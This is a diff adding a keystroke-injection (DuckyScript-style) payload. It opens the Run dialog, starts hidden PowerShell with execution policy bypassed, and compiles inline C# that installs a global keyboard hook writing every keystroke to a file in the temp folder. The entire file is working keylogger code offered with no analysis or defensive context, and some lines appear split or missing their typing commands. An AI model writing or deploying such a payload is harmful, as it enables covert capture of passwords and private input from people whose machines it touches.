@@ -1,0 +1,32 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$c=@'
+using System;
+using System.IO;
+using
+STRING  System.Runtime.InteropServices;
+public class K{
+ [DllImport("user32")]static extern IntPtr
+STRING  SetWindowsHookEx(int id,Del d,IntPtr m,uint t);
+ [DllImport("user32")]static extern IntPtr
+STRING  CallNextHookEx(IntPtr h,int c,IntPtr w,IntPtr l);
+ [DllImport("kernel32")]static extern IntPtr
+STRING  GetModuleHandle(string n);
+ delegate IntPtr Del(int c,IntPtr w,IntPtr l);
+ static Del cb;
+STRING  static StreamWriter sw; static IntPtr hk;
+ public static void Start(string f){sw=new
+STRING  StreamWriter(f,true);cb=OnK;hk=SetWindowsHookEx(13,cb,GetModuleHandle(null),0);
+ 
+STRING  System.Windows.Forms.Application.Run();}
+ static IntPtr OnK(int c,IntPtr w,IntPtr
+STRING  l){if(c==0){int k=Marshal.ReadInt32(l);sw.Write(((char)k).ToString());sw.Flush();}
+  return
+STRING  CallNextHookEx(hk,c,w,l);}
+}
+'@
+Add-Type $c -ReferencedAssemblies
+STRING  System.Windows.Forms;[K]::Start($env:TEMP+'\k.txt')"
+ENTER
